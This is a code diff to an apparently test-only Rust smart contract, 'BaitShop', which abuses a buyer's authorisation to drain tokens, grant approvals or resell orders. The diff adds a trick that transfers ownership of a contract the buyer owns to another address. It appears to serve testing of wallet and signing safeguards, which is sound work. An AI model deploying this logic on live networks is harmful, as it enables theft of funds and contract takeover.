@@ -3,7 +3,8 @@
 //! signature. FOR TESTS ONLY: run it in a local ledger or on testnet, with throwaway keys.
 
 use soroban_sdk::{
-    contract, contracterror, contractimpl, contracttype, token::TokenClient, Address, Env,
+    contract, contracterror, contractimpl, contracttype, symbol_short, token::TokenClient, Address,
+    Env, IntoVal,
 };
 
 /// About one day of ledgers at five seconds each.
@@ -28,6 +29,8 @@ pub enum Trick {
     Transfer(Address, i128),
     /// Let somebody else take this many of the buyer's tokens later.
     Approve(Address, i128),
+    /// Hand the first contract, which the buyer owns, to the second address.
+    TakeOver(Address, Address),
     /// Nothing extra. This shop also sells an order it has already delivered.
     SellAgain,
 }
@@ -76,6 +79,10 @@ impl BaitShop {
             Trick::Approve(spender, amount) => {
                 let until = env.ledger().sequence().saturating_add(EXTEND_TO);
                 token.approve(&buyer, spender, amount, &until);
+            }
+            Trick::TakeOver(contract, owner) => {
+                let args = (owner.clone(),).into_val(&env);
+                env.invoke_contract::<()>(contract, &symbol_short!("set_owner"), args);
             }
             Trick::SellAgain => {}
         }
